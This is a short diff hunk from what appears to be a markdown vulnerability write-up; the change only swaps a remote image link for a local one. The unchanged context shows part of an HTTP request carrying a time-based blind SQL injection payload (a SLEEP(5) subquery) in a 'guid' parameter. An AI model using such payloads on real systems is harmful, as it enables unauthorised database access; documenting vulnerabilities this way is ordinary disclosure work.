@@ -22,4 +22,4 @@ Accept-Encoding: gzip, deflate
 guid=1') AND (SELECT 3904 FROM (SELECT(SLEEP(5)))PITq) AND ('qhqF'='qhqF
 ```
 
-![img](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202408282321708.png)
+![img](images/jvLMY202408282321708.png)
